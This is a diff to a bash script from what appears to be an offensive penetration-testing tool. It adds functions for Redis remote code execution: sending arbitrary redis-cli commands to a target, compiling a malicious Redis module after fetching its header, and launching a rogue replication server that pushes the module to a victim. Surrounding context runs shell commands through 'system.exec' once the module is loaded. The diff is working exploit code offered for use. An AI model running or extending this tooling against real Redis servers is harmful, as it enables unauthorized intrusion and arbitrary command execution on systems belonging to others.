@@ -267,6 +267,15 @@ run_redis_cli() {
     if [[ ! -z $password ]]; then
         password_option="-a $password"
     fi
+    local redis_command=""
+    if [[ ! -z $1 ]]; then
+        redis_command="$1"
+    fi
+    if [[ ! -z $redis_command ]]; then
+        echo "Executing Redis command: $redis_command"
+        redis-cli -h $target_ip -p $target_port $password_option $redis_command | tee >(remove_color_to_log "$log_dir/redis_$target_ip.log")
+        return 0
+    fi
     if [[ ! -z $cmd ]] && [[ ! -z $redis_version ]]; then
         echo "Executing command: $cmd, assuming rogue module was loaded"
         redis-cli -h $target_ip -p $target_port $password_option system.exec "$cmd" | tee >(remove_color_to_log "$log_dir/redis_$target_ip.log")
@@ -310,6 +319,32 @@ perform_redis_module_exploit() {
     fi
     echo "MODULE LOAD $module_path/$exploit_output"
     echo "inject_command \"whoami\""
+}
+
+create_redis_module() {
+    echo "Creating Redis module shared library..."
+    exploit_dir="exploit_redis_module"
+    if [[ ! -d $exploit_dir ]]; then
+        mkdir "$exploit_dir"
+    fi
+    local redismodule_header_url="https://raw.githubusercontent.com/RedisLabsModules/RedisModulesSDK/refs/heads/master/"
+    if [[ -z $redis_version ]]; then
+        redismodule_header_url+="redismodule.h"
+        redis_version="latest"
+    else 
+        redismodule_header_url+="$redis_version/redismodule.h"
+    fi
+    if [[ ! -f "$exploit_dir/redismodule.h" ]]; then
+        wget "$redismodule_header_url" -O "$exploit_dir/redismodule.h"
+    fi
+    linux_c_file_name="redis_module.c"
+    if [[ -z $exploit_output ]]; then
+        exploit_output="redis_module.so"
+    fi
+    compile_command="gcc -o $exploit_output -shared -fPIC $linux_c_file_name"
+    compile_exploit=true
+    create_linux_exploits_generic
+
 }
 
 perform_mysql_udf_exploit() {
@@ -381,6 +416,10 @@ perform_redis_sync_exploit() {
     fi
     if [[ -z $host_port ]]; then
         host_port=6379
+    fi
+    if pgrep -f "python3 redis-rogue-server.py"; then
+        echo "Redis rogue server is already running"
+        return 0
     fi
     python3 redis-rogue-server.py --rhost "$target_ip" --rport "$target_port" --lhost "$host_ip" --lport "$host_port"
     popd || return 1
